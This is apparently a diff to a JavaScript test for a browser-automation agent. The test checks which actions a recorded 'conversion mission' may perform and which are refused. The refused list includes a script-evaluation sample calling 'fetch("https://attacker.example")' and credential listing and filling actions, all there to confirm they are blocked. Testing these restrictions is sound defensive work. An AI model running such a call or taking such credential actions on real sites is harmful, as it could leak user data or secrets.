@@ -188,6 +188,7 @@ test('the conversion mission opens and reads the pages its recording holds, and 
     { action: 'navigate', url: 'HTTPS://SHOP.EXAMPLE:443/cart' },
     { action: 'back' }, { action: 'reload' }, { action: 'activateTab', tabId: 't1' },
     { action: 'snapshot', role: 'button', name: 'Checkout' },
+    { action: 'snapshot', since: 'previous' },
   ];
   for (const body of allowed) {
     const before = reachedDesktop.length;
@@ -211,11 +212,13 @@ test('the conversion mission opens and reads the pages its recording holds, and 
     { action: 'navigate' },
     { action: 'evaluate', expression: 'fetch("https://attacker.example")' },
     { action: 'target', operation: 'click', uid: '1' },
+    { action: 'wait', condition: 'visible', selector: 'button' },
     { action: 'input', event: { type: 'text', text: 'x' } },
     { action: 'newTab', url: 'https://shop.example/' },
     { action: 'closeTab', tabId: 't1' },
     { action: 'screenshot' },
     { action: 'listCredentials' }, { action: 'fillCredential', credentialId: 'c1' },
+    { action: 'chooseNavigation', target: 'Contact', candidates: [{ role: 'link', uid: '1', label: 'Support' }] },
     { action: 'dialogRespond', dialogId: 'd', accept: true },
     { action: 'fileUploadBegin', chooserId: 'c', name: 'a', size: 1 },
     { action: 'downloadRead', downloadId: 'd', offset: 0, length: 1 },
